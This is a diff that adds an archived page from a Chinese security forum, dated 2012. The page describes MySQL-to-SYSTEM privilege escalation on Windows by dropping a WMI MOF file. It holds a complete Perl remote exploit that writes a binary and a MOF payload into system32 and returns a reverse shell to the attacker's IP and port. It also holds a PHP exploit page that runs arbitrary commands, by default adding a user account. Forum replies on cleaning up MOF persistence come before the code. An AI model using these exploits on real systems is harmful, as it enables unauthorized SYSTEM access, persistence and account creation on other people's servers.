@@ -1,0 +1,375 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Mysql结合mof权限提升(Windows)</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Mysql结合mof权限提升(Windows)</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2012-12-21 22:38:08
+
+<br>
+
+浏览：8035
+
+&nbsp;&nbsp;
+
+评论：78
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Mysql结合mof权限提升(Windows)</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-21 22:38:08</span>
+<span class="meta_comments"><a href="articles-21251.html#comments">78</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">8035</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+漏洞正是工业级病毒Stuxnet所用的0day之一<br>
+<div class="quote"><blockquote>windows写权限变成可执行权限的利用喜)<br>
+xsser<br>
+Windows 管理规范 (WMI) 提供了以下三种方法编译到 WMI 存储库的托管对象格式 (MOF) 文件： <br>
+方法 1： 运行 MOF 文件指定为命令行参数将 Mofcomp.exe 文件。 <br>
+Method2： 使用 IMofCompiler 接口和 $ CompileFile 方法。 <br>
+方法 3： 拖放到 %SystemRoot%\System32\Wbem\MOF 文件夹的 MOF 文件。 <br>
+Microsoft 建议您到存储库编译 MOF 文件使用前两种方法。也就是运行 Mofcomp.exe 文件，或使用 IMofCompiler::CompileFile 方法。 <br>
+<br>
+第三种方法仅为向后兼容性与早期版本的 WMI 提供，并因为此功能可能不会提供在将来的版本后，不应使用。 <br>
+<br>
+很多测试的时候会用得到吧，另外感觉应该有其他很多地方得机制可以导致自动启动？<br>
+<br>
+<br>
+鬼哥&nbsp;&nbsp;：<br>
+<a href="https://www.t00ls.com/space-uid-4991.html" target="_blank"><span style="color:#ED7E13">@xsser</span></a> 我现在只想知道怎么停止已执行的mof，昨天测试的时候放了个.mof到C:\WINDOWS\system32\wbem\mof\ 从昨天晚上一直到现在还在每过5秒就执行次 加个用户，搞的我郁闷死了。。。<br>
+<br>
+昨天听 B1n4ry 说把net stop winmgmt 服务停止后，然后在删除了加进去的.mof OK 没继续执行了，，但是我怕服务器出现问题又把winmgmt 服务启动了， 邪恶 又开始5秒后自动加用户！<br>
+<br>
+咋办。。<br>
+<br>
+whking&nbsp;&nbsp;<br>
+<a href="https://www.t00ls.com/space-uid-5284.html" target="_blank"><span style="color:#ED7E13">@鬼哥</span></a> 删除C:\WINDOWS\system32\wbem\mof\good 添加的mof后，在启动winmgmt 没出现加账户啊！<br>
+C:\Documents and Settings\Administrator&gt;net stop winmgmt<br>
+Windows Management Instrumentation 服务正在停止.<br>
+Windows Management Instrumentation 服务已成功停止。<br>
+C:\Documents and Settings\Administrator&gt;net start winmgmt<br>
+Windows Management Instrumentation 服务正在启动 .<br>
+Windows Management Instrumentation 服务已经启动成功。<br>
+<br>
+鬼哥&nbsp;&nbsp;<br>
+<a href="https://www.t00ls.com/space-uid-4991.html" target="_blank"><span style="color:#ED7E13">@xsser</span></a> 我错了，，，正确的方式是：<br>
+第一 net stop winmgmt 停止服务，<br>
+第二 删除文件夹：C:\WINDOWS\system32\wbem\Repository\<br>
+第三 net start winmgmt 启动服务<br>
+<br>
+第四：完毕不会在执行了。C:\WINDOWS\system32\wbem\Repository\ 放的是储存库　我们执行的.mof都会被加入到这个库了。然后一直按脚本设置的时间执行。。　删除后　重新启动　会重建个默认储存库　这样我们先前执行mof就没了<br>
+<br>
+ </blockquote></div><br>
+
+<br>
+perl利用代码<div id="code0"><pre><code class="php"># MySQL on Windows Remote Exploit<br>
+# Leverages file privileges to obtain a SYSTEM shell<br>
+# tested o windows server 2003<br>
+# Will retrieve the equivalent of:<br>
+#C:\Users\kingcope\Downloads\nc11nt&gt;nc -v -l -p 5555<br>
+#listening on [any] 5555 ...<br>
+#connect to [192.168.2.150] from isowarez [192.168.2.150] 60357<br>
+#Microsoft Windows [Version 5.2.3790]<br>
+#(C) Copyright 1985-2003 Microsoft Corp.<br>
+#<br>
+#C:\WINDOWS\system32&gt;whoami<br>
+#whoami<br>
+#nt authority\system<br>
+#<br>
+#C:\WINDOWS\system32&gt;<br>
+#<br>
+use DBI();<br>
+use Encode;<br>
+$|=1;<br>
+<br>
+if ($#ARGV != 4) {<br>
+print "MySQL on Windows Remote Exploit (requires user with 'file' privs)\n";<br>
+print "Usage: perl mysql_win_remote.pl &lt;target&gt; &lt;user&gt; &lt;password&gt; &lt;yourip&gt; &lt;yourport&gt;\n";<br>
+print "Example: perl mysql_win_remote.pl 192.168.2.100 root \"\" 192.168.2.150 5555\n";<br>
+exit;<br>
+}<br>
+<br>
+$database = "mysql";<br>
+$host = $ARGV[0];<br>
+$user = $ARGV[1];<br>
+$password = $ARGV[2];<br>
+$ip = $ARGV[3];<br>
+$port = $ARGV[4];<br>
+<br>
+$payload = "#pragma namespace(\"\\\\\\\\.\\\\root\\\\subscription\")<br>
+<br>
+instance of __EventFilter as \$EventFilter<br>
+{<br>
+&nbsp; &nbsp; EventNamespace = \"Root\\\\Cimv2\";<br>
+&nbsp; &nbsp; Name&nbsp;&nbsp;= \"filtP2\";<br>
+&nbsp; &nbsp; Query = \"Select * From __InstanceModificationEvent \"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\"Where TargetInstance Isa \\\"Win32_LocalTime\\\" \"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\"And TargetInstance.Second = 5\";<br>
+&nbsp; &nbsp; QueryLanguage = \"WQL\";<br>
+};<br>
+<br>
+instance of ActiveScriptEventConsumer as \$Consumer<br>
+{<br>
+&nbsp; &nbsp; Name = \"consPCSV2\";<br>
+&nbsp; &nbsp; ScriptingEngine = \"JScript\";<br>
+&nbsp; &nbsp; ScriptText = <br>
+&nbsp; &nbsp; \"var WSH = new ActiveXObject(\\\"WScript.Shell\\\")\\nWSH.run(\\\"event.exe $ip $port\\\")\";<br>
+};<br>
+<br>
+instance of __FilterToConsumerBinding<br>
+{<br>
+&nbsp; &nbsp; Consumer&nbsp; &nbsp;= \$Consumer;<br>
+&nbsp; &nbsp; Filter = \$EventFilter;<br>
+};";<br>
+<br>
+my $dbh = DBI-&gt;connect("DBI:mysql:database=$database;host=$host;",<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$user, $password,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{'RaiseError' =&gt; 0});<br>
+<br>
+sub createblobs {<br>
+$tablename = shift;<br>
+$file = shift;<br>
+eval { $dbh-&gt;do("DROP TABLE $tablename") };<br>
+print "Dropping $tablename failed: $@\n" if $@;<br>
+<br>
+$dbh-&gt;do("CREATE TABLE $tablename (data LONGBLOB)");<br>
+<br>
+open FILE, "&lt;$file";<br>
+$size = -s $file;<br>
+binmode FILE;<br>
+$len = read(FILE, $data, $size);<br>
+print $len."\n";<br>
+close FILE;<br>
+<br>
+my $sql = "INSERT INTO $tablename VALUES (?)";<br>
+<br>
+my $sth = $dbh-&gt;prepare($sql) or do {<br>
+&nbsp; &nbsp; die "It didn't work. [$DBI::errstr]\n";<br>
+};<br>
+$sth-&gt;bind_param(1, $data);<br>
+$sth-&gt;execute or do {<br>
+&nbsp; &nbsp; die "It didn't work. [$DBI::errstr]\n";<br>
+};<br>
+$sth-&gt;finish();<br>
+}<br>
+<br>
+my $sth = $dbh-&gt;prepare("SELECT \@\@version_compile_os;");<br>
+$sth-&gt;execute();<br>
+<br>
+while (my @row = $sth-&gt;fetchrow_array()) {<br>
+print "MySQL Version: $row[0]\n";<br>
+}<br>
+if (!$row[0] =~ /win/i) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "\nThis is not a Windows MySQLD!\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit;<br>
+}<br>
+print "W00TW00T!\n";<br>
+<br>
+createblobs("table1", "event.exe");<br>
+<br>
+open FILE, "&gt;nullevt.mof";<br>
+print FILE $payload;<br>
+close FILE;<br>
+<br>
+createblobs("table2", "nullevt.mof");<br>
+<br>
+$dbh-&gt;do("SELECT data FROM table1 INTO DUMPFILE 'c:/windows/system32/event.exe'");<br>
+$dbh-&gt;do("SELECT data FROM table2 INTO DUMPFILE 'c:/windows/system32/wbem/mof/nullevt.mof'");<br>
+<br>
+$dbh-&gt;disconnect();<br>
+<br>
+print "done.";</code></pre></div>这个脚本只能针对开启远程连接的账户，只能远程利用<br>
+laterain2给出了Php版 本地的EXP<br>
+<a href="https://www.t00ls.com/viewthread.php?tid=21268&amp;page=1&amp;extra=#pid326360" target="_blank">https://www.t00ls.com/viewthread.php?tid=21268&amp;page=1&amp;extra=#pid326360</a><div id="code1"><pre><code class="php">&lt;html&gt;<br>
+&lt;head&gt;&lt;title&gt;Win MOF Shell&lt;/title&gt;&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;form action="" method="post"&gt;<br>
+Host:<br>
+&lt;input type="text" name="host" value="127.0.0.1:3306"&gt;<br>
+User:<br>
+&lt;input type="text" name="user" value="root"&gt;<br>
+Pass:<br>
+&lt;input type="password" name="pass" value=""&gt;<br>
+DBname:<br>
+&lt;input type="text" name="dbname" value="mysql"&gt;<br>
+Cmd:<br>
+&lt;input type="text" name="cmd" value="net user test test /add" size="35"&gt;<br>
+MofPath:<br>
+&lt;input type="text" name="mofname" value="c:/windows/system32/wbem/mof/hacking.mof" size="35"&gt;<br>
+&lt;input type="submit" value="Exploit"&gt;<br>
+&lt;/form&gt;<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;<br>
+&lt;?php<br>
+if(isset($_REQUEST['host'])&amp;&amp;isset($_REQUEST['user'])&amp;&amp;isset($_REQUEST['dbname'])&amp;&amp;isset($_REQUEST['cmd'])&amp;&amp;isset($_REQUEST['mofname']))<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$mysql_server_name=$_REQUEST['host'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$mysql_username=$_REQUEST['user'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if(isset($_REQUEST['pass']))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $mysql_password=$_REQUEST['pass'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $mysql_password='';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$mysql_database=$_REQUEST['host'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$cmdshell=$_REQUEST['cmd'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$mofname=$_REQUEST['mofname'];<br>
+}<br>
+else<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "Form Input not enough";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;exit;<br>
+}<br>
+$conn=mysql_connect($mysql_server_name,$mysql_username,$mysql_password,$mysql_database);<br>
+<br>
+$payload = "#pragma namespace(\"\\\\\\\\\\\\\\\\.\\\\\\\\root\\\\\\\\subscription\")<br>
+<br>
+instance of __EventFilter as \$EventFilter<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;EventNamespace = \"Root\\\\\\\\Cimv2\";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Name&nbsp;&nbsp;= \"filtP2\";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Query = \"Select * From __InstanceModificationEvent \"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\"Where TargetInstance Isa \\\\\"Win32_LocalTime\\\\\" \"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;\"And TargetInstance.Second = 5\";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;QueryLanguage = \"WQL\";<br>
+};<br>
+<br>
+instance of ActiveScriptEventConsumer as \$Consumer<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Name = \"consPCSV2\";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ScriptingEngine = \"JScript\";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ScriptText = <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;\"var WSH = new ActiveXObject(\\\\\"WScript.Shell\\\\\")\\\\nWSH.run(\\\\\"$cmdshell\\\\\")\";<br>
+};<br>
+<br>
+instance of __FilterToConsumerBinding<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Consumer = \$Consumer;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Filter = \$EventFilter;<br>
+};";<br>
+<br>
+mysql_select_db($mysql_database,$conn);<br>
+$sql="select '$payload' into dumpfile '$mofname';";<br>
+if(mysql_query($sql))<br>
+{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "Exploit Success!!!";<br>
+}<br>
+mysql_close($conn);<br>
+?&gt;</code></pre></div>参考：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fsupport.microsoft.com%2Fkb%2F245773%2Fzh-cn" target="_blank">http://support.microsoft.com/kb/245773/zh-cn</a> <br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.exploit-db.com%2Fexploits%2F23083%2F" target="_blank">http://www.exploit-db.com/exploits/23083/</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fmsdn.microsoft.com%2FZH-CN%2Flibrary%2Fwindows%2Fdesktop%2Faa394171" target="_blank">http://msdn.microsoft.com/ZH-CN/library/windows/desktop/aa394171</a>(v=vs.85).aspx</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
